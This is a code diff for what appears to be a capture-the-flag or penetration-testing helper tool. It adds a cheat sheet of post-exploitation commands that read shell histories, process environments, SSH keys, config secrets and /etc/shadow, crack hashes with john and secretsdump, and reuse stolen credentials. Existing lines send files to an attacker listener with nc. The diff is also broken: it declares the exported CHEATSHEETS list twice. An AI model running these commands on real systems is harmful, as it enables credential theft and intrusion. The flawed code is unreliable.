@@ -50,7 +50,7 @@ const fileTransfer: WorkstationItem = {
     { id: "nc-send", label: "Send with nc (receiver)", command: "nc -lvnp {FILEPORT} > {FILE}", newTab: true },
     { id: "nc-recv", label: "Send with nc (sender)", command: "nc {LHOST} {FILEPORT} < {FILE}" },
     { id: "scp", label: "SCP", command: "scp {FILE} {USER}@{RHOST}:/tmp/{FILE}" },
-    { id: "b64-enc", label: "Base64 encode (source)", command: "base64 -w0 {FILE}", explain: "Copy the output, then decode on the target." },
+    { id: "b64-enc", label: "Base64 encode (source)", command: "base64 {FILE} | tr -d '\\n'", explain: "Copy the output, then decode on the target." },
     { id: "b64-dec", label: "Base64 decode (target)", command: "echo <base64> | base64 -d > {FILE}", runnable: false },
   ],
 };
@@ -73,6 +73,130 @@ const enumeration: WorkstationItem = {
   ],
 };
 
+const lootHunting: WorkstationItem = {
+  id: "loot-hunting",
+  name: "Loot & Flag Hunting",
+  category: "Cheat-sheets",
+  summary: "Find flags, configs, keys, histories, archives and crackable hashes. Driven by FILE in the Context bar.",
+  kind: "snippets",
+  snippets: [
+    {
+      id: "find-name",
+      group: "Search (driven by FILE)",
+      label: "Search by name",
+      command: "find / -iname '*{FILE}*' 2>/dev/null",
+      explain: "Set FILE in the Context bar (e.g. flag, user.txt, secret, .pem).",
+    },
+    {
+      id: "find-exact",
+      label: "Exact filename match",
+      command: "find / -name '{FILE}' -type f 2>/dev/null",
+    },
+    {
+      id: "find-details",
+      label: "Search with permissions & size",
+      command: "find / -iname '*{FILE}*' -exec ls -la {} + 2>/dev/null",
+    },
+    {
+      id: "find-fast",
+      label: "Fast search (common dirs)",
+      command: "find /home /root /var/www /tmp /opt -iname '*{FILE}*' 2>/dev/null",
+      explain: "Checks common loot locations without scanning the entire disk.",
+    },
+    {
+      id: "grep-content",
+      label: "Search inside file contents",
+      command: "grep -rn '{FILE}' /home /var/www /opt /etc 2>/dev/null | head -n 50",
+      explain: "Set FILE to a keyword like flag{, password, or API_KEY.",
+    },
+    {
+      id: "recent-files",
+      label: "Recently modified (last 60m)",
+      command: "find / -mmin -60 -type f 2>/dev/null | grep -vE '/proc/|/sys/'",
+      explain: "Catches files the box builder created or modified last.",
+    },
+    {
+      id: "config-loot",
+      group: "Credentials & configs",
+      label: "App config files",
+      command: "find / -type f \\( -name '.env' -o -name 'wp-config.php' -o -name 'config.php' -o -name 'settings.py' -o -name 'database.yml' \\) 2>/dev/null",
+      explain: "Where database passwords and app secrets usually live.",
+    },
+    {
+      id: "ssh-keys",
+      label: "SSH keys & authorized_keys",
+      command: "find / -type f \\( -name 'id_rsa' -o -name 'id_ed25519' -o -name 'authorized_keys' \\) 2>/dev/null",
+    },
+    {
+      id: "all-history",
+      label: "All users' shell history",
+      command: "cat /root/.*_history /home/*/.*_history 2>/dev/null",
+    },
+    {
+      id: "env-secrets",
+      label: "Environment & process secrets",
+      command: "env; cat /proc/*/environ 2>/dev/null | tr '\\0' '\\n' | sort -u",
+      explain: "Cloud keys, tokens and DB URLs often leak in environment variables.",
+    },
+    {
+      id: "unshadow",
+      group: "Hash cracking prep",
+      label: "Linux /etc/shadow (unshadow)",
+      command: "unshadow passwd shadow > hashes.txt && john hashes.txt",
+      explain: "Grab /etc/passwd and /etc/shadow first. Hashcat mode: -m 1800 ($6$), -m 500 ($1$), -m 3200 ($2y$).",
+    },
+    {
+      id: "sam-dump",
+      label: "Windows SAM + SYSTEM",
+      command: "impacket-secretsdump -sam sam.bak -system system.bak LOCAL",
+      explain: "Extracts NTLM hashes offline (crack with hashcat -m 1000).",
+    },
+    {
+      id: "ssh2john",
+      label: "SSH key passphrase",
+      command: "ssh2john {FILE} > ssh.hash && john ssh.hash",
+      explain: "Set FILE to the looted private key filename.",
+    },
+    {
+      id: "archive-list",
+      group: "Archives",
+      label: "List archive contents",
+      command: "unzip -l {FILE} 2>/dev/null || 7z l {FILE}",
+      explain: "Inspect contents before trying to crack.",
+    },
+    {
+      id: "zip2john",
+      label: "Crack password-protected zip",
+      command: "zip2john {FILE} > zip.hash && john zip.hash",
+    },
+    {
+      id: "rar-7z-john",
+      label: "Crack rar / 7z (reference)",
+      command: "rar2john <file.rar> > hash.txt   # or 7z2john <file.7z> > hash.txt",
+      runnable: false,
+    },
+    {
+      id: "git-repos",
+      group: "Source & backups",
+      label: "Find .git repos",
+      command: "find / -name '.git' -type d 2>/dev/null",
+      explain: "Inside a repo, run: git log -p, git status, git stash list, git diff.",
+    },
+    {
+      id: "backup-files",
+      label: "Backup & temp files",
+      command: "find / -type f \\( -name '*.bak' -o -name '*.old' -o -name '*~' \\) 2>/dev/null",
+    },
+    {
+      id: "cred-reuse",
+      group: "Reminder",
+      label: "Credential reuse checklist",
+      command: "# Try looted creds on: su <user>, ssh, mysql, smb, winrm, web logins",
+      runnable: false,
+    },
+  ],
+};
+
 const pivoting: WorkstationItem = {
   id: "pivoting",
   name: "Pivoting & Tunnels",
@@ -89,3 +213,4 @@ const pivoting: WorkstationItem = {
 };
 
 export const CHEATSHEETS: WorkstationItem[] = [ttyUpgrade, fileTransfer, enumeration, pivoting];
+export const CHEATSHEETS: WorkstationItem[] = [ttyUpgrade, fileTransfer, enumeration, lootHunting, pivoting];
